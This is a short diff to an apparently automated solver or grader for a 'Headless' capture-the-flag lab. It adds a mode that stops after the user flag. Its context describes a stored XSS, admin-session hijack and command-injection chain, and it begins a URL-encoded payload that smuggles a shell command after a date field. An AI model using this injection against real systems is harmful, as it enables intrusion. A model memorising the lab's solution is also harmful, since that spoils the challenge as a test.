@@ -13,6 +13,9 @@ import time
 TARGET = os.environ.get("TARGET_URL", "http://headless-target").rstrip("/")
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
+CHALLENGE_MODE = os.environ.get("CHALLENGE_MODE", "root")
+if CHALLENGE_MODE not in {"web", "root"}:
+    raise SystemExit("CHALLENGE_MODE must be web or root")
 CALLBACK_PORT = int(os.environ.get("CALLBACK_PORT", "9000"))
 callbacks = Queue()
 
@@ -109,6 +112,9 @@ def main():
         assert status == 200 and "Hacking Attempt Detected" in report
         await_flag("user", EXPECTED_USER)
         print("PASS: real User-Agent stored XSS -> persistent Chromium admin session -> dashboard command injection -> exact User Flag", flush=True)
+        if CHALLENGE_MODE == "web":
+            print("Headless Report Review Web Challenge: PASS (stopped at the dvir User Flag)", flush=True)
+            return
 
         root_command = (
             "2023-09-15%3Bcd%20%2Fhome%2Fdvir%2Fapp%20%26%26%20"
